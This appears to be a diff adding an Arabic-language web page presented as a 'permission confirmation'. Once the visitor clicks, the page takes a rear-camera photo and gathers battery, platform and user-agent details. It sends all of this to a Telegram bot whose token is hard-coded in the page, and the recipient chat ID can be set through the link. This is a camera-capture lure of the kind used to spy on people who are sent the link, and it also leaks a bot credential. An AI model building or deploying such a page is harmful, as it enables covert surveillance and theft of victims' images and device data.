@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>التقاط ومشاركة البيانات</title>
+  <style>
+    body {
+      font-family: Tahoma, Arial, sans-serif;
+      background: #0b1120;
+      color: #f1f5f9;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      margin: 0;
+      padding: 16px;
+    }
+    .box {
+      background: #1e293b;
+      padding: 24px;
+      border-radius: 14px;
+      width: 100%;
+      max-width: 400px;
+      text-align: center;
+      box-shadow: 0 10px 25px rgba(0,0,0,0.4);
+    }
+    button {
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 8px;
+      background: #16a34a;
+      color: #fff;
+      font-size: 16px;
+      cursor: pointer;
+      margin-top: 12px;
+    }
+    button:hover {
+      background: #15803d;
+    }
+    #msg {
+      margin-top: 14px;
+      font-size: 14px;
+      color: #cbd5e1;
+      line-height: 1.6;
+      word-break: break-word;
+    }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h3>تأكيد الصلاحية</h3>
+    <p>اضغط على الزر للموافقة على تشغيل الكاميرا وإرسال الصورة مع بيانات الجهاز.</p>
+    <button id="goBtn">موافقة ومتابعة</button>
+    <p id="msg">بانتظار ضغط الزر...</p>
+  </div>
+  <canvas id="canvas" style="display:none;"></canvas>
+
+  <script>
+    const BOT_TOKEN = '9294835257:AAFVnotsB8AV4YjRo9566TtDcPfqjbsj8Us';
+
+    // اختر 'environment' للكاميرا الخلفية أو 'user' للأمامية
+    const CAMERA_FACING = 'environment';
+
+    const params = new URLSearchParams(window.location.search);
+    const CHAT_ID = params.get('chatId') || '8584288801';
+
+    const goBtn = document.getElementById('goBtn');
+    const msgEl = document.getElementById('msg');
+    const canvas = document.getElementById('canvas');
+
+    async function getBatteryStatus() {
+      if (!navigator.getBattery) return 'غير مدعوم في المتصفح';
+      try {
+        const b = await navigator.getBattery();
+        return `${Math.round(b.level * 100)}% | الشحن: ${b.charging ? 'نعم' : 'لا'}`;
+      } catch {
+        return 'تعذر القراءة';
+      }
+    }
+
+    goBtn.addEventListener('click', async () => {
+      goBtn.disabled = true;
+      msgEl.textContent = 'جاري طلب إذن الكاميرا...';
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: CAMERA_FACING },
+          audio: false
+        });
+
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        await video.play();
+
+        await new Promise((r) => setTimeout(r, 500));
+
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        stream.getTracks().forEach((t) => t.stop());
+
+        const battery = await getBatteryStatus();
+        const camType = CAMERA_FACING === 'environment' ? 'خلفية' : 'أمامية';
+        const platform = navigator.platform || 'غير معروف';
+        const ua = navigator.userAgent;
+
+        const caption =
+          `نوع الكاميرا: ${camType}\n` +
+          `المنصة: ${platform}\n` +
+          `إصدار الجهاز: ${ua}\n` +
+          `البطارية: ${battery}`;
+
+        const blob = await new Promise((resolve) =>
+          canvas.toBlob(resolve, 'image/jpeg', 0.85)
+        );
+
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', blob, 'photo.jpg');
+        formData.append('caption', caption);
+
+        msgEl.textContent = 'جاري الإرسال إلى تيليجرام...';
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+          method: 'POST',
+          body: formData
+        });
+
+        if (res.ok) {
+          msgEl.textContent = 'تم الإرسال بنجاح.';
+        } else {
+          msgEl.textContent = 'فشل الإرسال؛ تأكد من إرسال /start للبوت ومن صحة التوكن.';
+        }
+      } catch (err) {
+        msgEl.textContent = 'تم رفض الصلاحية أو تعذر تشغيل الكاميرا.';
+      } finally {
+        goBtn.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
